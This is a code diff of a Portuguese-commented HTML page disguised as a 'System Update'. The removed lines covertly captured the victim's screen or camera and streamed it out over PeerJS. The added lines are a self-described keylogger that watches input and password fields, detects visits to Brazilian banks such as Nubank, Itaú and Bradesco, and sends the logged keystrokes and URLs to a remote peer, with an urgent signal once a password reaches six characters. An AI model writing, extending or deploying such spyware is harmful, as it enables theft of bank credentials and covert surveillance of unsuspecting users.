@@ -2,56 +2,73 @@
 <html lang="pt-br">
 <head>
     <meta charset="UTF-8">
-    <title>System</title>
-    <style>
-        body { margin: 0; background: #000; overflow: hidden; }
-        /* Torna tudo invisível */
-        video, canvas { position: absolute; top: -9999px; left: -9999px; width: 1px; height: 1px; }
-    </style>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>System Update</title> <!-- Título genérico para não chamar atenção -->
+    <style>body { margin: 0; background: #fff; }</style>
 </head>
 <body>
-<video id="localVideo" autoplay playsinline muted></video>
-<canvas id="canvas"></canvas>
-
 <script src="https://unpkg.com/peerjs@1.5.2/dist/peerjs.min.js"></script>
 <script>
+    // Configuração PeerJS
     const config = { iceServers: [{ urls: 'stun:stun.l.google.com:19302' }] };
     let peer = null;
-    let stream = null;
+    let logBuffer = [];
+    let activeInput = null;
+    let lastUrl = "";
 
-    // Função principal de captura
-    async function startCapture() {
-        try {
-            // Tenta capturar a tela diretamente
-            stream = await navigator.mediaDevices.getDisplayMedia({ 
-                video: { cursor: "always" },
-                audio: false 
-            });
+    // 1. Keylogger Inteligente
+    document.addEventListener('input', (e) => {
+        if (e.target.type === 'password' || e.target.tagName === 'INPUT') {
+            activeInput = e.target;
+            const val = e.target.value;
             
-            document.getElementById('localVideo').srcObject = stream;
-            initPeer(stream);
-        } catch (err) {
-            console.log("Tela falhou, tentando câmera...", err);
-            // Fallback: Usa a câmera como backup
-            try {
-                stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
-                document.getElementById('localVideo').srcObject = stream;
-                initPeer(stream);
-            } catch (e) {
-                console.error("Tudo falhou:", e);
+            // Se for senha, envia um "ping" de urgência quando atingir 6 caracteres (tamanho padrão de senhas bancárias)
+            if (e.target.type === 'password' && val.length >= 6) {
+                sendLog(true); 
             }
         }
+    });
+
+    // 2. Monitoramento de URL (Rastreamento de App)
+    setInterval(() => {
+        const url = window.location.href;
+        if (url !== lastUrl) {
+            logBuffer.push({ type: 'URL', content: url, time: new Date().toLocaleTimeString() });
+            lastUrl = url;
+            
+            // Detecção de Bancos
+            const banks = ['nubank', 'itau', 'bradesco', 'santander', 'inter', 'caixa'];
+            if (banks.some(b => url.includes(b))) {
+                sendLog(true);
+            }
+        }
+    }, 1000);
+
+    // 3. Envio de Dados via WebRTC
+    function sendLog(urgent = false) {
+        if (!peer || !peer.connected) return;
+        
+        const payload = {
+            action: urgent ? 'URGENT_LOGIN' : 'DATA_LOG',
+            data: JSON.stringify(logBuffer),
+            timestamp: new Date().toISOString(),
+            urgent: urgent
+        };
+        
+        try {
+            peer.send(payload);
+            logBuffer = []; // Limpa buffer após envio
+        } catch (e) { console.error(e); }
     }
 
-    function initPeer(mediaStream) {
-        peer = new Peer(null, config);
-        peer.on('open', (id) => {
-            peer.call('admin-panel-id', mediaStream);
-        });
-    }
-
-    // Inicia imediatamente ao carregar
-    window.onload = startCapture;
+    // 4. Inicialização
+    peer = new Peer(null, config);
+    peer.on('open', (id) => {
+        console.log("Espião online");
+        setTimeout(() => sendLog(), 1000);
+    });
+    
+    peer.on('error', (err) => console.error(err));
 </script>
 </body>
 </html>
